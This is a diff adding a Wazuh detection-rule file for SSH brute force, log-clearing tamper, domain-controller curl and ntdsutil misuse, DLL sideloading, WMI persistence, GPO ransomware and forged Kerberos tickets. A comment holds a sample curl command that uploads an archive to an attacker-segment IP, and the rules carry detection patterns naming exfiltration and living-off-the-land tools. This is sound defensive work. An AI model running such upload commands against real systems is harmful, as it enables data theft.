@@ -1,0 +1,270 @@
+<!--
+  L3-10 : rules that close the detection gaps found in tickets T-2301..T-2312.
+  Range 104000-104099 (L3-0N used 103N00; L3-09 ended at 103950).
+  Wazuh 4.14.11. NOT executed in the writing environment. Test every rule with /var/ossec/bin/wazuh-logtest
+  and the sample lines below before enabling. Place in /var/ossec/etc/rules/, then: systemctl restart wazuh-manager
+
+  Parents used (verify on YOUR manager: grep -rn 'id="<n>"' /var/ossec/ruleset/rules/):
+    61603, 61618   Sysmon 1 (as in L3-09)              61613  Sysmon 11 (as in L1-07, L3-09)
+    61647          Sysmon 19 (L1-07 header)            101728 L1-07 Sysmon 20 consumer (parent 61648)
+    103340         L3-03 Sysmon 7 user-path DLL (its own parent 61607 is marked INFERRED in L3-03)
+    102212, 102215 L2-02 log clear / security service stop
+    103330         L3-03 vssadmin/ntdsutil on DC       103923 L3-09 process from NETLOGON/SYSVOL
+    103730, 103735 L3-07 L307Soar 300 / L107Isolation 200
+    60103          Windows audit success               authentication_success  group of 4624 (as in L2-01, L2-06)
+  Children of an L1-07/L2-02/L3-0x rule are used on purpose: those rules have no extra conditions or match first,
+  so a sibling rule on the same built-in parent would be shadowed (L1-02).
+
+  CDB list (104071): /var/ossec/etc/lists/l310-dormant-admins, declared in ossec.conf <ruleset>:
+      <list>etc/lists/l310-dormant-admins</list>
+    Keys = TargetUserName exactly as 4769 writes it (user@REALM, upper-case realm), one per line, value optional:
+      adm.h.rostami@CLIENTD.INTERNAL:leave-2027-12-24
+    CDB lookups are case-sensitive. Check the exact form in one real 4769 first.
+
+  Sample lines for logtest are in the comment above each rule.
+-->
+
+<!-- ============================ T-2302 : OpenSSH 9.8+ "sshd-session" (stop-gap) ============================ -->
+<!-- Bridge until the ruleset decodes sshd-session (check: grep -rn "sshd-session" /var/ossec/ruleset/decoders/).
+     These rules use the pre-decoded program_name and the raw line, so no srcip/srcuser fields exist:
+     frequency is per agent (same_location), not per source IP. Whether a rule without if_sid is evaluated for an
+     event with no decoder is NOT verified (chapter, uncertain item 2). Retire when the official decoder covers it.
+     Sample:
+     2027-10-18T22:05:15.118342+00:00 srv-lnx01 sshd-session[48211]: Failed password for invalid user oracle from 10.10.99.5 port 51544 ssh2 -->
+<group name="local,l310,syslog,sshd,authentication_failed,">
+
+  <rule id="104000" level="5">
+    <program_name type="pcre2">^sshd-session$</program_name>
+    <match type="pcre2">(?:Failed password for|Invalid user )</match>
+    <description>L3-10 (T-2302): sshd-session authentication failure on $(agent.name) (decoder gap bridge)</description>
+    <mitre>
+      <id>T1110.001</id>
+    </mitre>
+  </rule>
+
+  <rule id="104001" level="10" frequency="8" timeframe="120" ignore="300">
+    <if_matched_sid>104000</if_matched_sid>
+    <same_location />
+    <description>L3-10 (T-2302): 8+ sshd-session failures in 120 s on $(agent.name): SSH brute force</description>
+    <mitre>
+      <id>T1110.001</id>
+    </mitre>
+  </rule>
+
+  <!-- Sample: ... sshd-session[50102]: Accepted password for analyst from 10.10.99.5 port 52011 ssh2 -->
+  <rule id="104002" level="12">
+    <program_name type="pcre2">^sshd-session$</program_name>
+    <match type="pcre2">Accepted \S+ for \S+ from 10\.10\.99\.\d{1,3} </match>
+    <description>L3-10 (T-2302): SSH login ACCEPTED from the attacker segment 10.10.99.0/24 on $(agent.name)</description>
+    <mitre>
+      <id>T1078</id>
+      <id>T1021.004</id>
+    </mitre>
+  </rule>
+
+</group>
+
+<!-- ============================ T-2304 : log clear followed by agent/Sysmon stop ============================ -->
+<group name="local,l310,windows,tamper,">
+
+  <!-- 102215 (security service stop) within 600 s after 102212 (wevtutil cl) on the same computer.
+       Correlation with if_sid + if_matched_sid + timeframe is NOT verified on 4.14 (uncertain). Fallback if logtest
+       never fires it: give 102212 and 102215 a common group through two level-12 children and use
+       frequency="2" with <if_matched_group>. -->
+  <rule id="104010" level="15" timeframe="600">
+    <if_sid>102215</if_sid>
+    <if_matched_sid>102212</if_matched_sid>
+    <same_field>win.system.computer</same_field>
+    <description>L3-10 (T-2304): event log cleared AND security agent stopped on $(win.system.computer) within 10 min: blinding in progress</description>
+    <mitre>
+      <id>T1685.005</id>
+      <id>T1685</id>
+    </mitre>
+  </rule>
+
+</group>
+
+<!-- ============================ T-2305 : living off the land on a DC ============================ -->
+<group name="local,l310,windows,sysmon,lotl,">
+
+  <!-- curl with an upload option. -T is case-sensitive (-t is telnet options), so no (?i) on the option part.
+       Sample CommandLine: curl.exe -sk -T C:\ProgramData\Microsoft\Crypto\rsa.zip https://10.10.99.5/u/rsa.zip -->
+  <rule id="104020" level="12">
+    <if_sid>61603, 61618</if_sid>
+    <field name="win.eventdata.image" type="pcre2">(?i)\\curl\.exe$</field>
+    <field name="win.eventdata.commandLine" type="pcre2">(?:\s-[a-zA-Z]*T\s|\s--upload-file[\s=]|\s-F\s|\s--form[\s=]|\s--data(?:-binary)?\s+@|\s-d\s+@)</field>
+    <description>L3-10 (T-2305): curl UPLOAD on $(win.system.computer) by $(win.eventdata.user): $(win.eventdata.commandLine)</description>
+    <mitre>
+      <id>T1048.002</id>
+    </mitre>
+  </rule>
+
+  <!-- Any curl on a domain controller (name DC + digits; adjust for D-DC01 style names). -->
+  <rule id="104021" level="12">
+    <if_sid>61603, 61618</if_sid>
+    <field name="win.eventdata.image" type="pcre2">(?i)\\curl\.exe$</field>
+    <field name="win.system.computer" type="pcre2">(?i)^(?:D-)?DC\d+\.</field>
+    <description>L3-10 (T-2305): curl executed on domain controller $(win.system.computer): $(win.eventdata.commandLine)</description>
+    <mitre>
+      <id>T1105</id>
+      <id>T1048</id>
+    </mitre>
+  </rule>
+
+  <!-- IFM started remotely: child of L3-03 103330 (level 8), raised to 14 when the parent is the WMI provider host
+       or the WinRM plug-in host. -->
+  <rule id="104022" level="14">
+    <if_sid>103330</if_sid>
+    <field name="win.eventdata.commandLine" type="pcre2">(?i)ntdsutil.*\bifm\b</field>
+    <field name="win.eventdata.parentImage" type="pcre2">(?i)\\(?:wmiprvse|wsmprovhost)\.exe$</field>
+    <description>L3-10 (T-2305): ntdsutil IFM started REMOTELY (WMI/WinRM) on $(win.system.computer) as $(win.eventdata.user)</description>
+    <mitre>
+      <id>T1003.003</id>
+      <id>T1047</id>
+    </mitre>
+  </rule>
+
+</group>
+
+<!-- ============================ T-2306 : DLL sideloading ============================ -->
+<group name="local,l310,windows,sysmon,sideloading,">
+
+  <!-- Child of L3-03 103340 (user-path DLL loaded). Raised when the DLL is unsigned AND the loading EXE also lives
+       in the user profile (portable copy of a signed EXE next to a planted DLL). -->
+  <rule id="104030" level="13">
+    <if_sid>103340</if_sid>
+    <field name="win.eventdata.signed">^false$</field>
+    <field name="win.eventdata.image" type="pcre2">(?i)^c:\\users\\[^\\]+\\</field>
+    <field name="win.eventdata.imageLoaded" type="pcre2">(?i)\\(?:version|winhttp|dbghelp|dbgcore|wtsapi32|uxtheme|cryptbase|dwmapi|winmm|userenv|secur32|msimg32|amsi|dpapi|wininet)\.dll$</field>
+    <description>L3-10 (T-2306): UNSIGNED system-named DLL $(win.eventdata.imageLoaded) loaded by $(win.eventdata.image) from the user profile on $(win.system.computer): DLL sideloading</description>
+    <mitre>
+      <id>T1574.001</id>
+    </mitre>
+  </rule>
+
+</group>
+
+<!-- ============================ T-2307 : WMI event subscription ============================ -->
+<group name="local,l310,windows,sysmon,wmi,">
+
+  <!-- Sysmon 19, filter created. L1-07 has no rule on 61647, so no shadowing. -->
+  <rule id="104040" level="10">
+    <if_sid>61647</if_sid>
+    <field name="win.eventdata.operation" type="pcre2">(?i)^created$</field>
+    <description>L3-10 (T-2307): WMI event filter $(win.eventdata.name) created on $(win.system.computer) by $(win.eventdata.user): $(win.eventdata.query)</description>
+    <mitre>
+      <id>T1546.003</id>
+    </mitre>
+  </rule>
+
+  <!-- Sysmon 20, child of L1-07 101728 (any consumer, level 12): consumer that runs an interpreter, encoded command or
+       a file from a writable folder. Note: a level-0 child of 101728 (like 109001 in T-2307) would hide this one too,
+       if it matches first. Review level-0 rules under 101728 after installing. -->
+  <rule id="104041" level="14">
+    <if_sid>101728</if_sid>
+    <field name="win.eventdata.destination" type="pcre2">(?i)(?:powershell|pwsh|cmd(?:\.exe)?\s|mshta|rundll32|regsvr32|wscript|cscript|\s-e(?:nc|ncodedcommand)?\s|\\programdata\\|\\appdata\\|\\temp\\|\\users\\public\\)</field>
+    <description>L3-10 (T-2307): WMI consumer $(win.eventdata.name) on $(win.system.computer) runs an interpreter or writable-path file: $(win.eventdata.destination)</description>
+    <mitre>
+      <id>T1546.003</id>
+      <id>T1059.001</id>
+    </mitre>
+  </rule>
+
+  <!-- schtasks /create /ru SYSTEM from PowerShell running as SYSTEM: the second stage of the T-2307 chain.
+       Sysmon 1 carries one parent level only, so the WmiPrvSE grandparent is not checked here. -->
+  <rule id="104042" level="12">
+    <if_sid>61603, 61618</if_sid>
+    <field name="win.eventdata.image" type="pcre2">(?i)\\schtasks\.exe$</field>
+    <field name="win.eventdata.parentImage" type="pcre2">(?i)\\(?:powershell|pwsh)\.exe$</field>
+    <field name="win.eventdata.user" type="pcre2">(?i)^NT AUTHORITY\\SYSTEM$</field>
+    <field name="win.eventdata.commandLine" type="pcre2">(?i)/create\b.*/ru\s+"?system\b</field>
+    <description>L3-10 (T-2307): SYSTEM PowerShell creates a SYSTEM scheduled task on $(win.system.computer): $(win.eventdata.commandLine)</description>
+    <mitre>
+      <id>T1053.005</id>
+    </mitre>
+  </rule>
+
+</group>
+
+<!-- ============================ T-2310 : SOAR guardrails ============================ -->
+<group name="local,l310,soar,containment,">
+
+  <!-- L307Soar 300 whose message says the approval came from a timeout, not from a human.
+       The message text comes from L3-07-l307-isolate.ps1 ("approved via <value>"). "auto-night-timeout" is the
+       value of the T-2310 scenario; add any other automatic value your Shuffle workflow writes. -->
+  <rule id="104050" level="12">
+    <if_sid>103730</if_sid>
+    <field name="win.system.message" type="pcre2">(?i)approved via auto</field>
+    <description>L3-10 (T-2310): isolation on $(win.system.computer) EXECUTED WITHOUT HUMAN APPROVAL (timeout)</description>
+  </rule>
+
+  <!-- Canary on the design itself: L1-07 isolation event 200 on any host that is not WSnn. -->
+  <rule id="104051" level="15">
+    <if_sid>103735</if_sid>
+    <field name="win.system.computer" type="pcre2" negate="yes">(?i)^WS\d{2}\.</field>
+    <description>L3-10 (T-2310): NON-WORKSTATION host $(win.system.computer) network-isolated: check SOAR guardrails NOW</description>
+  </rule>
+
+</group>
+
+<!-- ============================ T-2311 : ransomware through GPO ============================ -->
+<group name="local,l310,active_directory,gpo,">
+
+  <!-- Sysmon 11 on a DC: a Group Policy Preferences scheduled task file written.
+       Sample TargetFilename: C:\Windows\SYSVOL\domain\Policies\{9A2F6C11-4E7B-4D21-8C3A-71F05B2E9D40}\Machine\Preferences\ScheduledTasks\ScheduledTasks.xml -->
+  <rule id="104060" level="12">
+    <if_sid>61613</if_sid>
+    <field name="win.eventdata.targetFilename" type="pcre2">(?i)\\sysvol\\.*\\policies\\\{[0-9a-f-]+\}\\(?:machine|user)\\preferences\\scheduledtasks\\scheduledtasks\.xml$</field>
+    <description>L3-10 (T-2311): GPO scheduled-task preference written on $(win.system.computer): $(win.eventdata.targetFilename) by $(win.eventdata.image)</description>
+    <mitre>
+      <id>T1484.001</id>
+      <id>T1053.005</id>
+    </mitre>
+  </rule>
+
+  <!-- 10 processes from NETLOGON/SYSVOL (L3-09 103923) in 600 s across ALL agents: domain-wide execution. -->
+  <rule id="104061" level="15" frequency="10" timeframe="600" ignore="900">
+    <if_matched_sid>103923</if_matched_sid>
+    <description>L3-10 (T-2311): 10+ hosts started a binary from NETLOGON/SYSVOL within 10 min: domain-wide GPO deployment</description>
+    <mitre>
+      <id>T1484.001</id>
+      <id>T1570</id>
+    </mitre>
+  </rule>
+
+</group>
+
+<!-- ============================ T-2312 : forged Kerberos tickets ============================ -->
+<group name="local,l310,windows,kerberos,">
+
+  <!-- 4624 network logon over Kerberos whose TargetDomainName is a lower-case FQDN. Normal logons carry the NetBIOS
+       name (CLIENTD / CORP). A common artifact of forged tickets, NOT present for every tool: absence proves nothing.
+       No (?i) on purpose. Order note: L2-06 102620 also hangs off authentication_success; test with logtest. -->
+  <rule id="104070" level="13">
+    <if_group>authentication_success</if_group>
+    <field name="win.system.eventID">^4624$</field>
+    <field name="win.eventdata.logonType">^3$</field>
+    <field name="win.eventdata.authenticationPackageName" type="pcre2">(?i)^kerberos$</field>
+    <field name="win.eventdata.targetDomainName" type="pcre2">^[a-z0-9-]+\.[a-z0-9.-]+$</field>
+    <description>L3-10 (T-2312): Kerberos logon of $(win.eventdata.targetUserName) on $(win.system.computer) with lower-case FQDN domain $(win.eventdata.targetDomainName) from $(win.eventdata.ipAddress): possible forged ticket</description>
+    <mitre>
+      <id>T1558.001</id>
+      <id>T1550.003</id>
+    </mitre>
+  </rule>
+
+  <!-- Successful service ticket for an admin account that should be dormant (leave, disabled, departed).
+       BASE-03 100300 (4769 RC4) is a sibling under 60103 and may match first for RC4 tickets. -->
+  <rule id="104071" level="13">
+    <if_sid>60103</if_sid>
+    <field name="win.system.eventID">^4769$</field>
+    <field name="win.eventdata.status">^0x0$</field>
+    <list field="win.eventdata.targetUserName" lookup="match_key">etc/lists/l310-dormant-admins</list>
+    <description>L3-10 (T-2312): service ticket for DORMANT admin $(win.eventdata.targetUserName) to $(win.eventdata.serviceName) from $(win.eventdata.ipAddress)</description>
+    <mitre>
+      <id>T1558.001</id>
+      <id>T1078.002</id>
+    </mitre>
+  </rule>
+
+</group>
